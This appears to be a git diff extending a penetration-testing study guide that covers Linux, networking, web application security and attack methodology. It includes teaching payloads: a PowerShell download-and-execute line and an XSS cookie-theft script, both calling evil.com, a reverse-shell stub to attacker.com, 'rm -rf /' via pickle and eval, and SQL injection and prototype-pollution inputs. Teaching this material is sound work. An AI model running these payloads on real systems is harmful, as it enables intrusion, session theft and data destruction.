+IEX (IWR 'http://evil.com/script.ps1')  # Download & execute in memory
+[System.Convert]::FromBase64String()     # Decode base64 payloads
+-EncodedCommand  # Pass base64 encoded commands
+-ExecutionPolicy Bypass  # Bypass script restrictions
+-WindowStyle Hidden  # Hide window from user
 ```
-
-#### Windows Security Features
-- **TPM (Trusted Platform Module)**: Hardware security chip for encryption keys
-- **TPM Bypass for Windows 11**: Registry modifications to skip TPM check
-- **BitLocker**: Full disk encryption tied to TPM
-- **Secure Boot**: UEFI feature preventing unsigned OS loading
-- **ASLR**: Randomizes memory addresses to prevent exploits
-- **DEP**: Prevents code execution in data areas
 
 ### Linux Systems Architecture
 
-#### Linux Fundamentals
-- **ROOT User**: UID 0, unrestricted access (# prompt vs $ prompt)
-- **Kernel vs Userspace**: Core system vs application layer
-- **Everything is a file**: Devices, processes appear as files
-- **File Descriptors**: 0=stdin, 1=stdout, 2=stderr
+#### Linux Kernel vs Distribution (Analogy for Beginners)
+- **Kernel**: The engine of a car - does the actual work
+  - Linux kernel versions: 5.x, 6.x (major.minor.patch)
+  - Controls hardware, memory, processes
+  - Same kernel can power different distros
+- **Distribution**: The complete car with interior, body, features
+  - Ubuntu, Debian, RedHat, Arch - all use Linux kernel
+  - Each adds package managers, default software, configurations
+  - Like car manufacturers using same engine differently
+
+#### Understanding ROOT in Linux
+- **root user**: UID (User ID) 0 - god mode on system
+- **# prompt vs $ prompt**: # means root, $ means regular user
+- **sudo**: "Super User DO" - temporary root privileges
+- **Why dangerous**: No safety checks, can delete everything with one command
+
+#### File System Hierarchy Standard (FHS) - Why Organized This Way
+```
+/                   # Root - Everything starts here (unlike Windows C:\)
+├── /bin           # Binaries - Essential commands (ls, cat, etc.)
+├── /boot          # Boot files - Kernel lives here
+├── /dev           # Devices - Everything is a file in Linux, even hardware
+│   ├── /dev/null  # Black hole - discards everything sent to it
+│   ├── /dev/zero  # Infinite zeros - used for wiping
+│   └── /dev/random # Random data generator
+├── /etc           # "Editable Text Configuration" - System configs
+│   ├── /etc/passwd    # User list (world-readable) - not passwords!
+│   ├── /etc/shadow    # Actual password hashes (root only)
+│   ├── /etc/sudoers   # Who can sudo - edit with visudo only
+│   └── /etc/hosts     # Static IP mappings - old school DNS
+├── /home          # User homes - like C:\Users in Windows
+├── /mnt           # Mount point - temporary drive mounting
+├── /opt           # Optional software - third-party apps
+├── /proc          # Process info - virtual filesystem, not real files
+├── /root          # Root's home - not same as / root
+├── /tmp           # Temporary - often cleared on reboot, world-writable
+├── /usr           # User System Resources (not "user")
+├── /var           # Variable data - logs, mail, websites
+└── /dev/shm       # Shared memory - RAM disk, leaves no disk traces
+```
+
+#### Important Linux Concepts
+
+##### Everything is a File Philosophy
+- Devices: `/dev/sda` (hard drive)
+- Processes: `/proc/1234/` (process info)
+- Even network connections appear as files
+- Why powerful: Same commands work on everything
+
+##### Dotfiles (Hidden Files)
+- **. prefix**: Makes files hidden (`.bashrc`, `.ssh/`)
+- **Why**: Reduces clutter, protects configs
+- `ls -a`: Shows all including hidden
+- Security: Attackers hide tools as dotfiles
+
+##### File Descriptors
+- **0**: stdin (standard input) - keyboard
+- **1**: stdout (standard output) - screen
+- **2**: stderr (standard error) - error messages
+- Usage: `command 2>/dev/null` (hide errors)
+
+#### Linux Commands - Complete Context
+```bash
+# The 'cd -' trick - Return to previous directory
+cd /very/long/path/name
+cd /another/path
+cd -  # Back to /very/long/path/name
+
+# The 'type' command - Shows what something really is
+type ls  # ls is aliased to 'ls --color=auto'
+type cd  # cd is a shell builtin
+type python  # python is /usr/bin/python
+
+# Shell Initialization Files
+/etc/profile     # System-wide login shell config
+~/.profile       # User login shell config  
+~/.bashrc        # Interactive non-login shell
+# Order matters: /etc/profile → ~/.profile → ~/.bashrc
+
+# Process Management Deep Dive
+ps aux  # a=all users, u=user format, x=include no-tty processes
+# USER PID %CPU %MEM VSZ RSS TTY STAT START TIME COMMAND
+# VSZ = Virtual memory Size
+# RSS = Resident Set Size (actual RAM used)
+# STAT: S=sleeping, R=running, Z=zombie
+
+# The sudo vs su difference
+sudo command     # Run one command as root
+sudo -i         # Root shell with root environment
+su              # Switch user (to root if no user specified)
+su -            # Switch with login shell (full environment)
+
+# Package Management Context
+apt update       # Updates package LIST, not packages
+apt upgrade      # Actually upgrades packages
+apt dist-upgrade # Upgrades + handles dependencies intelligently
+# Why both update and upgrade? Separates metadata from actual changes
+
+# The 'time' command - Performance measurement
+time ls  # Shows real/user/sys time
+# real = wall clock time
+# user = CPU time in user mode
+# sys = CPU time in kernel mode
+
+# The 'ar' command - Archive manipulation (not commonly known)
+ar -t library.a  # List contents of static library
+ar -x library.a  # Extract files from archive
+
+# Compilation Process
+gcc -o program source.c  # Basic compilation
+# -Wall: All warnings
+# -g: Debug symbols
+# -O2: Optimization level 2
+# -fPIC: Position Independent Code (for libraries)
+make  # Reads Makefile, compiles only changed files
+make install  # Typically copies binaries to system locations
+```
+
+##### What is a Makefile?
+```makefile
+# Automates compilation - defines dependencies and commands
+target: dependencies
+    command
+    
+program: main.c utils.c
+    gcc -o program main.c utils.c -Wall
+    
+clean:
+    rm -f program *.o
+    
+# Run with: make (builds first target) or make clean
+```
+
+#### System Architecture Concepts
+
+##### CPU Architectures Explained
+- **i386**: Intel 80386 - first 32-bit x86 processor
+- **i486**: Added integrated FPU (Floating Point Unit)
+- **i586**: Pentium - superscalar architecture
+- **i686**: Pentium Pro and later - modern 32-bit
+- **x86_64/amd64**: 64-bit extension of x86
+- Why it matters: Determines which binaries you can run
+
+##### Linux on ARM
+- **armel**: ARM EABI (Embedded ABI) Little Endian - older ARM
+- **armhf**: ARM Hard Float - uses hardware FPU
+- **arm64/aarch64**: 64-bit ARM
+- Context: Raspberry Pi, mobile devices, IoT
+
+##### Multi-Processing Explained
+```
+Single-core: One worker doing tasks sequentially
+Multi-core: Multiple workers doing tasks in parallel
+Hyper-threading: One worker pretending to be two (SMT - Simultaneous MultiThreading)
+Multi-processor: Multiple CPUs, each potentially multi-core
+
+The kernel divides time into slices (milliseconds):
+- Process A gets 10ms
+- Context switch (save A's state)
+- Process B gets 10ms
+- Repeat
+Appears simultaneous to humans
+```
+
+### Storage & File Systems Deep Dive
+
+#### Partitioning Concepts
+- **MBR (Master Boot Record)**: 
+  - Old style, max 4 primary partitions
+  - Max 2TB disk size
+  - One primary can be "extended" containing logical partitions
+- **GPT (GUID Partition Table)**:
+  - Modern, 128 partitions
+  - Huge disk support (9.4 zettabytes)
+  - UEFI (Unified Extensible Firmware Interface) systems
+
+#### Why We Need Swap
+```
+Physical RAM: 8GB
+Running programs need: 12GB
+Swap partition: Overflow to disk
+
+When RAM full:
+1. Kernel identifies "cold" pages (unused memory)
+2. Writes to swap partition
+3. Frees RAM for active use
+4. Swaps back when needed
+
+Windows: pagefile.sys
+Linux: Dedicated partition (better performance)
+```
+
+#### GRUB (Grand Unified Bootloader) and Dual Boot
+```
+Windows + Linux dual boot:
+1. Install Windows first (it's selfish)
+2. Install Linux (GRUB detects Windows)
+3. GRUB menu appears on boot
+
+If you install Windows AFTER Linux:
+- Windows overwrites MBR with its bootloader
+- Linux still exists but can't boot
+- Fix: Boot Linux USB, reinstall GRUB
+```
+
+#### Encryption Concepts
+- **LUKS (Linux Unified Key Setup)**: Full disk encryption
+  - Master key encrypts data
+  - User passphrase unlocks master key
+  - Can have multiple passphrases (key slots)
+- **Hibernation Risk**: 
+  - RAM contents (including encryption keys) written to disk
+  - Swap must be encrypted or keys exposed
+- **Cold Boot**: RAM retains data briefly after power loss
+  - Freeze RAM with compressed air
+  - Data persists longer
+  - Transfer to another system to read
+
+#### LVM (Logical Volume Management) - Dynamic Storage
+```
+Traditional: Partition → Filesystem → Fixed size
+LVM: Physical Volume → Volume Group → Logical Volume → Flexible
+
+Why powerful:
+- Resize partitions on the fly
+- Span multiple disks
+- Snapshots for backups
+- Move data between disks while running
+```
+
+### Package Management Deep Dive
+
+#### Debian Packages Explained
+- **.deb files**: Debian packages (ar archives containing tar archives)
+- **dpkg**: Low-level package tool
+- **apt**: High-level, handles dependencies
+- **udeb**: Micro-deb for installers (smaller, fewer dependencies)
+
+#### Repository System
+```
+/etc/apt/sources.list structure:
+deb http://archive.ubuntu.com/ubuntu focal main restricted universe multiverse
+│   │                                  │     │                                  
+│   └─ Repository URL                  │     └─ Components
+│                                      └─ Distribution codename
+└─ Package type (deb = binary, deb-src = source)
+
+Components:
+- main: Officially supported
+- restricted: Proprietary drivers
+- universe: Community maintained
+- multiverse: Legal restrictions
+```
+
+### Networking Configuration
+
+#### Network Interfaces Explained
+- **eth0, eth1**: Ethernet interfaces (old naming)
+- **enpXsY**: New predictable naming (PCI slot X, port Y)
+- **wlan0**: Wireless interface
+- **lo**: Loopback (127.0.0.1) - always present
+
+#### Important Networking Files
+```bash
+/etc/network/interfaces     # Debian/Ubuntu network config
+/etc/resolv.conf           # DNS servers (often overwritten by NetworkManager)
+/etc/hosts                 # Static mappings (checked before DNS)
+/etc/hostname              # System hostname
+/etc/nsswitch.conf         # Name resolution order
+```
+
+### Security Features & Hardening
+
+#### PAM (Pluggable Authentication Modules)
+```
+Modular authentication system:
+/etc/pam.d/sshd  # SSH authentication rules
+/etc/pam.d/sudo  # Sudo authentication rules
+
+Example rule:
+auth required pam_unix.so  # Check Unix password
+auth required pam_google_authenticator.so  # Then check 2FA
+
+Stack authentication methods without changing programs
+```
+
+#### Linux Security Modules
+- **AppArmor**: Path-based MAC (Mandatory Access Control)
+  - Ubuntu default
+  - Profiles in `/etc/apparmor.d/`
+- **SELinux**: Label-based MAC
+  - RedHat default
+  - Everything has context (user:role:type:level)
+- **TCP Wrappers** (`/etc/hosts.allow`, `/etc/hosts.deny`):
+  - Simple access control
+  - Deprecated but still found
+
+#### System Hardening Tools
+- **lynis**: Security auditing tool
+  ```bash
+  lynis audit system  # Comprehensive security scan
+  ```
+- **rkhunter**: Rootkit hunter
+  ```bash
+  rkhunter --check  # Scan for rootkits
+  ```
+- **chkrootkit**: Another rootkit scanner
+- **fail2ban**: Blocks IPs after failed logins
+- **AIDE (Advanced Intrusion Detection Environment)**: File integrity monitoring
+- **checksecurity**: Debian security checker
+
+### DevTools and Browser Security
+
+#### Browser Developer Tools (F12)
+- **Elements/Inspector**: View/edit HTML and CSS live
+  - Security: Find hidden forms, parameters
+  - See actual vs displayed values
+- **Console**: JavaScript execution environment
+  - Test XSS payloads
+  - View errors that reveal info
+- **Network Tab**: All HTTP requests
+  - Find API endpoints
+  - See tokens, cookies
+  - Identify third-party resources
+- **Storage/Application**: Cookies, LocalStorage, SessionStorage
+  - Steal session tokens
+  - Modify client-side data
+- **Sources**: JavaScript files
+  - Find hardcoded keys
+  - Understand client logic
+- **Security Tab**: Certificate info, connection details
+
+#### Why DevTools Matter for Security
+```javascript
+// Hidden parameters discoverable in Elements
+<input type="hidden" name="isAdmin" value="false">
+// Change to true in DevTools
+
+// Console reveals errors
+console.log(apiKey);  // Oops, leaked API key
+
+// Network tab shows all requests
+POST /api/transfer
+{"amount": 100, "from": "checking", "to": "savings"}
+// Modify and replay
+```
 
 #### File System Hierarchy
 ```
@@ -2759,6 +3707,466 @@ systemctl list-timers      # Show timers
 ---
 
 ## Networking & Infrastructure
+
+### Network Models & Protocols (Complete)
+
+#### OSI Model - 7 Layers Explained with Examples
+1. **Physical**: Cables, electricity, light pulses (Cat5e, fiber optic)
+2. **Data Link**: Ethernet frames, MAC addresses, switches
+3. **Network**: IP addresses, routers, packets
+4. **Transport**: TCP/UDP, ports, segments
+5. **Session**: NetBIOS, SQL sessions, RPC
+6. **Presentation**: SSL/TLS encryption, compression, encoding
+7. **Application**: HTTP, FTP, SMTP - what users interact with
+
+#### TCP/IP Model - Practical Implementation
+1. **Network Access**: Combines Physical + Data Link
+2. **Internet**: IP routing between networks
+3. **Transport**: TCP (reliable) vs UDP (fast)
+4. **Application**: Everything else collapsed into one
+
+### Understanding URLs vs URIs
+- **URI (Uniform Resource Identifier)**: Generic identifier for resources
+- **URL (Uniform Resource Locator)**: Specific type of URI with location
+- **URN (Uniform Resource Name)**: Name without location
+- Example: `https://example.com/page` is both URI and URL
+
+### Core Protocols Deep Dive
+
+#### TCP Three-Way Handshake and Four-Way Termination
+```
+Connection Setup (SYN-SYNACK-ACK):
+Client → Server: SYN (Sequence number)
+Server → Client: SYN-ACK (Acknowledge + own sequence)
+Client → Server: ACK (Acknowledge server's sequence)
+
+Connection Teardown (FIN-ACK-FIN-ACK):
+Client → Server: FIN (Finished sending)
+Server → Client: ACK (Acknowledges FIN)
+Server → Client: FIN (Server finished too)
+Client → Server: ACK (Final acknowledgment)
+```
+
+#### Important Protocols Nobody Remembers
+- **RARP (Reverse ARP)**: MAC to IP lookup (opposite of ARP)
+- **TFTP (Trivial FTP)**: UDP port 69, no authentication - used for PXE boot
+- **NTP (Network Time Protocol)**: UDP 123 - used in amplification attacks
+- **LLMNR (Link-Local Multicast Name Resolution)**: Windows name resolution - Responder goldmine
+- **NBT-NS (NetBIOS Name Service)**: Legacy but enabled by default - credential harvesting
+- **mDNS (Multicast DNS)**: Bonjour/Avahi - service discovery on .local
+- **CDP/LLDP**: Cisco/Link Layer Discovery - information disclosure
+
+### Firewall Concepts (Detailed)
+
+#### Stateful vs Stateless Explained
+- **Stateless**: Each packet evaluated independently
+  - Faster but less secure
+  - Must explicitly allow return traffic
+- **Stateful**: Tracks connection state
+  - Knows if packet belongs to established connection
+  - Return traffic automatically allowed
+  - "The firewall remembers your conversation"
+
+#### Netfilter/iptables Chains
+```bash
+# Three default chains for filter table
+INPUT   # Packets destined for this host
+OUTPUT  # Packets originating from this host  
+FORWARD # Packets passing through (router mode)
+
+# Actions
+ACCEPT  # Allow packet
+DROP    # Silently discard
+REJECT  # Discard with error message
+LOG     # Log then continue to next rule
+
+# Example: Block everything except SSH
+iptables -P INPUT DROP  # Default policy DROP
+iptables -A INPUT -p tcp --dport 22 -j ACCEPT
+iptables -A INPUT -m state --state ESTABLISHED,RELATED -j ACCEPT
+```
+
+### Network Address Translation (NAT) Types
+- **SNAT (Source NAT)**: Changes source address - hiding internal IPs
+- **DNAT (Destination NAT)**: Changes destination - port forwarding
+- **PAT (Port Address Translation)**: Many internal IPs to one external
+- **NAT Types for gaming/P2P**:
+  - **Open NAT**: All ports forwarded
+  - **Moderate NAT**: Some ports restricted
+  - **Strict NAT**: Only responds to known connections
+
+### DNS (Domain Name System) Complete
+
+#### How DNS Really Works
+```
+User types: www.example.com
+1. Check browser cache
+2. Check OS cache
+3. Check /etc/hosts (or C:\Windows\System32\drivers\etc\hosts)
+4. Query configured DNS server (recursive resolver)
+5. Resolver queries root servers (.)
+6. Root returns .com nameservers
+7. Query .com nameservers
+8. Returns example.com nameservers
+9. Query example.com nameservers
+10. Returns IP for www.example.com
+11. Cache at every level
+```
+
+#### DNS Security Issues
+- **DNS Cache Poisoning**: Inject false records
+- **DNS Tunneling**: Exfiltrate data via DNS queries
+- **DNS Amplification**: Small query, large response for DDoS
+- **DNSSEC**: Cryptographic signing - rarely implemented properly
+
+### VoIP (Voice over IP) Security
+
+#### VoIP Components
+- **SIP (Session Initiation Protocol)**: Call setup/teardown
+- **RTP (Real-time Transport Protocol)**: Audio stream - often unencrypted
+- **IVR (Interactive Voice Response)**: "Press 1 for..." - can be manipulated
+- **PBX (Private Branch Exchange)**: Corporate phone system
+  - **Asterisk**: Open source PBX - often misconfigured
+
+#### VoIP Attacks
+- **Eavesdropping**: RTP streams often cleartext
+- **VLAN Hopping**: Access voice VLAN (often less secured)
+- **Toll Fraud**: Make expensive calls on victim's bill
+- **Voicemail Hacking**: Default PINs (1234, 0000)
+- **Caller ID Spoofing**: Trivial with VoIP
+
+---
+
+## Web Application Security (Complete Context)
+
+### HTTP Fundamentals with Full Context
+
+#### Why HTTP is Stateless and Cookies Exist
+```
+Problem: HTTP doesn't remember you between requests
+Each request is independent - no built-in sessions
+
+Solution: Cookies
+Server: "Here's a token: SESSION=abc123"
+Browser: Stores cookie, sends with every request
+Server: "Oh, it's you again!"
+
+Security implications:
+- Steal cookie = become that user
+- No HttpOnly flag = JavaScript can read
+- No Secure flag = Sent over HTTP
+```
+
+#### HTTP Methods and Idempotency
+```
+Safe Methods (Don't change server state):
+GET  - Retrieve data (SHOULD be safe but often isn't)
+HEAD - Like GET but headers only
+OPTIONS - What methods allowed (CORS preflight)
+
+Idempotent (Same result if repeated):
+GET, HEAD, PUT, DELETE
+
+Non-idempotent:
+POST - Each call might create new resource
+PATCH - Depends on current state
+
+Why it matters: CSRF attacks exploit non-safe methods
+```
+
+### CORS (Cross-Origin Resource Sharing) Explained
+
+#### Same-Origin Policy (SOP)
+```javascript
+// Page at https://example.com can access:
+https://example.com/api  ✓ Same origin
+http://example.com/api   ✗ Different protocol
+https://api.example.com  ✗ Different subdomain
+https://example.com:8080 ✗ Different port
+
+// Unless CORS headers allow it:
+Access-Control-Allow-Origin: https://trusted.com
+Access-Control-Allow-Credentials: true  // Includes cookies
+```
+
+#### Preflight Requests
+```
+Browser: "Can I make this request?"
+OPTIONS /api HTTP/1.1
+Origin: https://evil.com
+Access-Control-Request-Method: DELETE
+
+Server: "Here's what's allowed"
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Methods: GET, POST
+
+// If DELETE not listed, browser blocks actual request
+```
+
+### SQL Injection Deep Dive
+
+#### Why SQL Injection Works
+```sql
+-- Vulnerable code
+query = "SELECT * FROM users WHERE name = '" + userInput + "'"
+
+-- If userInput = admin' OR '1'='1
+-- Becomes: SELECT * FROM users WHERE name = 'admin' OR '1'='1'
+-- '1'='1' is always true, returns all users
+
+-- The '--' comment trick
+userInput = admin'--
+-- Becomes: SELECT * FROM users WHERE name = 'admin'--' AND password = 'whatever'
+-- Everything after -- is ignored
+```
+
+#### Second-Order SQL Injection
+```
+1. Register username: admin'--
+2. Stored in database as-is (escaped on insert)
+3. Later: Password reset function
+   query = "UPDATE users SET password = 'new' WHERE username = '" + stored_username + "'"
+4. Becomes: UPDATE users SET password = 'new' WHERE username = 'admin'--'
+5. Updates admin's password instead
+```
+
+### XSS Context Matters
+
+#### Where Your Injection Lands Changes Everything
+```html
+<!-- HTML Context -->
+<div>USER_INPUT</div>
+Payload: <script>alert(1)</script>
+
+<!-- Attribute Context -->
+<div title="USER_INPUT"></div>
+Payload: " onmouseover="alert(1)
+
+<!-- JavaScript Context -->
+<script>var x = 'USER_INPUT';</script>
+Payload: '; alert(1); //
+
+<!-- URL Context -->
+<a href="USER_INPUT">Click</a>
+Payload: javascript:alert(1)
+
+<!-- CSS Context -->
+<style>body { background: url('USER_INPUT'); }</style>
+Payload: '); }</style><script>alert(1)</script>
+```
+
+### Advanced Injection Techniques
+
+#### Template Injection Detection
+```
+{{7*7}}  = 49     # Jinja2, Django
+${7*7}   = 49     # JSP, Freemarker
+<%= 7*7 %> = 49   # ERB (Ruby)
+#{7*7}   = 49     # Thymeleaf
+
+// If output is 49, template is executing code
+// If output is {{7*7}}, it's just reflecting
+```
+
+#### Deserialization Explained
+```python
+# Serialization: Object → String for storage/transport
+import pickle
+data = {"user": "admin", "role": "user"}
+serialized = pickle.dumps(data)  # Binary string
+
+# Deserialization: String → Object
+restored = pickle.loads(serialized)  # Original object
+
+# Problem: Deserialization can execute code
+class Evil:
+    def __reduce__(self):
+        return (os.system, ('rm -rf /',))
+        
+# When deserialized, executes the command
+```
+
+### Node.js Specific Vulnerabilities
+
+#### Prototype Pollution
+```javascript
+// Vulnerable merge function
+function merge(target, source) {
+    for (let key in source) {
+        if (typeof source[key] === 'object') {
+            merge(target[key], source[key]);
+        } else {
+            target[key] = source[key];
+        }
+    }
+}
+
+// Attack payload
+{"__proto__": {"isAdmin": true}}
+
+// Now EVERY object has isAdmin = true
+console.log({}.isAdmin);  // true!
+```
+
+#### eval() and Why It's Evil
+```javascript
+// Never do this
+userInput = "1 + 1";
+result = eval(userInput);  // 2
+
+// Attacker input
+userInput = "require('child_process').exec('rm -rf /')";
+result = eval(userInput);  // System compromised
+```
+
+#### IIFE (Immediately Invoked Function Expression)
+```javascript
+// Normal function
+function normalFunc() { alert(1); }
+normalFunc();  // Must call separately
+
+// IIFE - Runs immediately
+(function() { alert(1); })();
+
+// Why useful in XSS
+<script>(function(){document.location='http://evil.com?c='+document.cookie})();</script>
+// Self-contained, no global variables
+```
+
+### Browser Security Features
+
+#### Content Security Policy (CSP)
+```
+Content-Security-Policy: default-src 'self'; script-src 'self' https://trusted.com
+
+Means:
+- Load resources only from same origin by default
+- Scripts only from self or trusted.com
+- Inline scripts blocked (no <script>alert(1)</script>)
+- eval() blocked
+
+Bypasses:
+- Find allowed domain with JSONP endpoint
+- Upload JS file if uploads allowed
+- Use 'unsafe-inline' or 'unsafe-eval' if present
+```
+
+#### Security Headers Explained
+```
+X-Frame-Options: DENY
+// Prevents page being framed (clickjacking protection)
+
+X-Content-Type-Options: nosniff  
+// Stop browser MIME type guessing (treats upload.jpg as image only)
+
+Strict-Transport-Security: max-age=31536000; includeSubDomains
+// Force HTTPS for 1 year, including subdomains
+
+X-XSS-Protection: 1; mode=block
+// Legacy XSS filter (deprecated, use CSP)
+```
+
+### Why "Let's say you are monitoring with Burp Suite"
+When testing, you might not see all parameters:
+1. Browse site normally
+2. Burp Proxy captures all requests
+3. Find parameter in POST: `isAdmin=false`
+4. URL doesn't show this parameter
+5. But you can add to GET: `?isAdmin=true`
+6. If poorly coded, might check GET before POST
+
+### Interstitial Pages and Open Redirects
+```
+Warning pages that appear before redirect:
+"You are leaving our site and going to: http://evil.com"
+[Continue] [Cancel]
+
+Why they exist: Legal/compliance
+Why they're bad: Users blindly click through
+Better: Just don't allow open redirects
+```
+
+---
+
+## Penetration Testing Methodology (Complete)
+
+### Reconnaissance - The Foundation
+
+#### Why "If you can find one AWS bucket, you can find more"
+- Companies use naming patterns: 
+  - company-prod, company-dev, company-test
+  - company-2019, company-2020, company-2021
+- Find one, enumerate pattern
+- Often dev/test less secured than prod
+
+#### Port Scanning Philosophy
+"Services can use ANY port. Consider UDP too!"
+- SSH on 443 looks like HTTPS to firewall
+- Database on 80 bypasses egress filtering
+- UDP often forgotten - SNMP, TFTP expose secrets
+
+#### Daily Monitoring Insights
+"Monitor daily differences of NMAP output"
+```bash
+# Monday scan
+22/tcp open ssh
+80/tcp open http
+
+# Tuesday scan  
+22/tcp open ssh
+80/tcp open http
+8080/tcp open http-proxy  # New! Deployment happened
+
+# 3 AM scan
+22/tcp open ssh
+80/tcp open http
+873/tcp open rsync  # Backup service only runs at night
+```
+
+### Exploitation Phase Context
+
+#### Why "Most sites aren't hacked via 0days"
+- Default credentials: admin/admin
+- Unpatched vulnerabilities: Years-old CVEs
+- Misconfigurations: Debug mode enabled
+- Weak passwords: Company name + year
+- Why burn a 0day when Password123 works?
+
+#### Living Off the Land Explained
+"Why upload tools when Windows has PowerShell?"
+```powershell
+# Instead of uploading netcat
+# Use built-in PowerShell
+$client = New-Object System.Net.Sockets.TCPClient('attacker.com',4444);
+$stream = $client.GetStream();
+# ...reverse shell without uploading anything
+```
+
+### Understanding Impact vs Vulnerability
+
+#### "Demonstrating Impact"
+Wrong: "I found SQL injection on your site"
+Right: "I found SQL injection and downloaded your entire customer database with 50,000 credit cards"
+
+Business understands the second one.
+
+### Target Classification in Practice
+```
+Primary: Domain Controller
+- Compromise = own entire network
+- Focus most effort here
+
+Secondary: HR Database  
+- Employee info for spear phishing
+- Not main goal but helps reach primary
+
+Tertiary: Old WordPress blog
+- Easy to pop
+- Use for initial foothold or distraction
+- Make noise here while real attack elsewhere
+```
+
+---
 
 ### Network Models & Protocols
 
